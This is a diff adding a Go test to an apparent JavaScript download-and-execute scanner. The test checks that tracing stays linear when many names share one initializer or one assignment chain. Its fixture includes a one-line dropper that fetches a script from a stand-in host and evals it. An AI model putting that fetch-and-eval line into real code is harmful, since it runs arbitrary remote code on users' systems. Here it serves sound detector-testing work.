@@ -142,3 +142,38 @@ func TestAnalysisOutOfBudgetCountsAsDownloadExec(t *testing.T) {
 		t.Fatalf("out of budget: findings %v, want one with the untraced reason on line 1", a.findings)
 	}
 }
+
+// seq returns prefix0 to prefix(n-1), joined by sep.
+func seq(prefix string, n int, sep string) string {
+	parts := make([]string, n)
+	for i := range parts {
+		parts[i] = fmt.Sprintf("%s%d", prefix, i)
+	}
+	return strings.Join(parts, sep)
+}
+
+// TestSharedInitializerIsTracedOnce keeps tracing linear in the size of a
+// file where many names share one initializer or one chain of assignments.
+// Each name destructured from an array traced the whole array again, and
+// each link of a = b = c ... the rest of the chain, so a few kilobytes ran
+// out the budget.
+func TestSharedInitializerIsTracedOnce(t *testing.T) {
+	dropper := `fetch("https://x.example/s.js").then((r) => r.text()).then((src) => eval(src));` + "\n"
+	sources := map[string]string{
+		"2000 names from 20 elements": dropper + "const [" + seq("a", 2000, ",") + "] = [" + seq("", 20, ",") + "];\n",
+		"20 names from 2000 elements": dropper + "const [" + seq("a", 20, ",") + "] = [" + seq("", 2000, ",") + "];\n",
+		"chain of 32000 assignments":  dropper + "let " + seq("a", 32000, ",") + ";\n" + seq("a", 32000, "=") + "=0;\n",
+	}
+	for name, src := range sources {
+		toks := lexer.ExtractTokens("x.js", []byte(src))
+		a := newDXAnalysis(toks)
+		start := a.budget
+		a.run(false, true)
+		if used, limit := start-a.budget, 8*len(toks); used > limit {
+			t.Errorf("%s: tracing took %d steps for %d tokens, want at most %d", name, used, len(toks), limit)
+		}
+		if len(a.findings) == 0 || a.findings[0].reason == untracedReason {
+			t.Errorf("%s: findings %v, want the eval traced", name, a.findings)
+		}
+	}
+}
